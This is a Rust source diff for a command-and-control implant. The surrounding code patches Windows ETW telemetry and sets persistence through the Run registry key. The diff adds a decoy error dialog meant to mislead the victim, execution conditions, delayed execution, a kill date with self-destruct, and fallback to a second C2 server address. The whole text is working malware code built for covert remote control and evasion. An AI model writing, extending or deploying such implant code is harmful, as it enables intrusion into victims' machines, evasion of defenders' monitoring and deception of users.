@@ -23,6 +23,7 @@ mod transport;
 mod dispatcher;
 pub mod sleep_obf;
 mod evasion;
+mod conditions;
 
 #[cfg(windows)]
 struct SchedulerPeriodGuard;
@@ -56,6 +57,33 @@ async fn main() {
     }
 }
 
+#[cfg(windows)]
+fn spawn_decoy_messagebox(title: &str, message: &str, icon_type: &str) {
+    use windows::core::PCWSTR;
+    use windows::Win32::UI::WindowsAndMessaging::{
+        MessageBoxW, MESSAGEBOX_STYLE, MB_OK, MB_ICONERROR, MB_ICONWARNING, MB_ICONINFORMATION
+    };
+
+    let title_wide: Vec<u16> = title.encode_utf16().chain(Some(0)).collect();
+    let message_wide: Vec<u16> = message.encode_utf16().chain(Some(0)).collect();
+
+    let style = match icon_type {
+        "error" => MB_ICONERROR,
+        "warning" => MB_ICONWARNING,
+        "info" => MB_ICONINFORMATION,
+        _ => MESSAGEBOX_STYLE(0),
+    } | MB_OK;
+
+    unsafe {
+        let _ = MessageBoxW(
+            None,
+            PCWSTR(message_wide.as_ptr()),
+            PCWSTR(title_wide.as_ptr()),
+            style,
+        );
+    }
+}
+
 async fn run_main() -> Result<()> {
     // Patch OS Telemetry immediately before loading anything else
     evasion::patch_etw();
@@ -80,6 +108,40 @@ async fn run_main() -> Result<()> {
     sys::start_window_watcher();
 
     let cfg = config::Config::load()?;
+
+    #[cfg(windows)]
+    if let Some(msg) = &cfg.msgbox_message && !msg.trim().is_empty() {
+        let title = cfg.msgbox_title.as_deref().unwrap_or("Error");
+        let icon = cfg.msgbox_icon.as_deref().unwrap_or("error");
+        spawn_decoy_messagebox(title, msg, icon);
+    }
+
+    if let Some(conds) = &cfg.conditions {
+        if !conditions::evaluate_conditions(conds) {
+            tracing::info!("Execution conditions not met, self-destructing.");
+            std::process::exit(0);
+        }
+    }
+
+    if let Some(delay) = cfg.delay_execution {
+        if delay > 0 {
+            tracing::info!("Delaying execution for {} seconds...", delay);
+            tokio::time::sleep(std::time::Duration::from_secs(delay)).await;
+        }
+    }
+
+    if let Some(kill_date) = cfg.kill_date {
+        if kill_date > 0 {
+            let now = std::time::SystemTime::now()
+                .duration_since(std::time::UNIX_EPOCH)
+                .unwrap_or_default()
+                .as_secs();
+            if now > kill_date {
+                tracing::warn!("Self-destruct: Current time ({}) is past the configured kill-date ({})", now, kill_date);
+                std::process::exit(0);
+            }
+        }
+    }
 
     // Establish persistence (copy to AppData + set HKCU Run key)
     persistence::ensure_persistence();
@@ -148,10 +210,11 @@ async fn run_main() -> Result<()> {
         let mut sleep_time = cfg.sleep_interval as f64;
         let mut success = false;
 
+        let mut connection_opt = None;
         tracing::debug!("Attempting to connect to {}", cfg.server_addr);
         match endpoint.connect(cfg.server_addr, &cfg.server_name) {
             Ok(connecting) => {
-                let connection_opt = match connecting.into_0rtt() {
+                connection_opt = match connecting.into_0rtt() {
                     Ok((conn, _zero_rtt_accepted)) => {
                         tracing::debug!("Connected to server via 0-RTT!");
                         Some(conn)
@@ -167,51 +230,81 @@ async fn run_main() -> Result<()> {
                         }
                     }
                 };
-                
-                if let Some(connection) = connection_opt {
-                let handle_res = dispatcher::handle_connection(
-                    connection.clone(),
-                    plugin_manager.clone(),
-                    &mut response_receiver,
-                    active_connection.clone(),
-                    )
-                    .await;
-                    *active_connection.write().await = None;
-
-                    match handle_res {
-                        Ok(server_sleep) => {
-                            if let Some(s) = server_sleep {
-                                sleep_time = s;
-                            }
-                            success = true;
-                        }
-                        Err(e) => {
-                            tracing::error!("Connection error: {}", e);
-                            let mut re_enroll = false;
-                            for cause in e.chain() {
-                                if let Some(quinn::ConnectionError::ApplicationClosed(ac)) = cause.downcast_ref::<quinn::ConnectionError>()
-                                    && ac.reason.as_ref() == b"re-enroll" {
-                                        re_enroll = true;
-                                        break;
-                                    }
-                            }
-                            if re_enroll {
-                                tracing::info!("Server requested re-enrollment. Resetting beacon state.");
-                                dispatcher::reset_first_beacon();
-                            }
-                        }
-                    }
-                    
-                    // Gracefully close connection after check-in/streaming is finished
-                    connection.close(0u32.into(), b"beacon_complete");
-                    let _ = endpoint.wait_idle().await;
-                }
             },
             Err(e) => tracing::error!("Failed to initiate connection: {}", e),
         }
 
+        // Try Fallback connection if primary failed and fallback is configured
+        if connection_opt.is_none() && let Some(fallback_addr) = cfg.fallback_addr {
+            tracing::info!("Primary connection failed. Attempting connection to fallback address: {}", fallback_addr);
+            match endpoint.connect(fallback_addr, &cfg.server_name) {
+                Ok(connecting) => {
+                    connection_opt = match connecting.into_0rtt() {
+                        Ok((conn, _zero_rtt_accepted)) => {
+                            tracing::debug!("Connected to fallback server via 0-RTT!");
+                            Some(conn)
+                        }
+                        Err(connecting) => match connecting.await {
+                            Ok(conn) => {
+                                tracing::debug!("Connected to fallback server via 1-RTT!");
+                                Some(conn)
+                            }
+                            Err(e) => {
+                                tracing::error!("Failed to establish fallback connection: {}", e);
+                                None
+                            }
+                        }
+                    };
+                },
+                Err(e) => tracing::error!("Failed to initiate fallback connection: {}", e),
+            }
+        }
+
+        if let Some(connection) = connection_opt {
+            let handle_res = dispatcher::handle_connection(
+                connection.clone(),
+                plugin_manager.clone(),
+                &mut response_receiver,
+                active_connection.clone(),
+            )
+            .await;
+            *active_connection.write().await = None;
+
+            match handle_res {
+                Ok(server_sleep) => {
+                    if let Some(s) = server_sleep {
+                        sleep_time = s;
+                    }
+                    success = true;
+                }
+                Err(e) => {
+                    tracing::error!("Connection error: {}", e);
+                    let mut re_enroll = false;
+                    for cause in e.chain() {
+                        if let Some(quinn::ConnectionError::ApplicationClosed(ac)) = cause.downcast_ref::<quinn::ConnectionError>()
+                            && ac.reason.as_ref() == b"re-enroll" {
+                                re_enroll = true;
+                                break;
+                            }
+                    }
+                    if re_enroll {
+                        tracing::info!("Server requested re-enrollment. Resetting beacon state.");
+                        dispatcher::reset_first_beacon();
+                    }
+                }
+            }
+            
+            // Gracefully close connection after check-in/streaming is finished
+            connection.close(0u32.into(), b"beacon_complete");
+            let _ = endpoint.wait_idle().await;
+        }
+
         if success {
             consecutive_failures = 0;
+            if let Some(0) = cfg.kill_date {
+                tracing::warn!("Run-once payload completed successfully. Self-destructing!");
+                std::process::exit(0);
+            }
         } else {
             consecutive_failures = (consecutive_failures + 1).min(20);
             let base_sleep = (cfg.sleep_interval as f64).max(1.0);
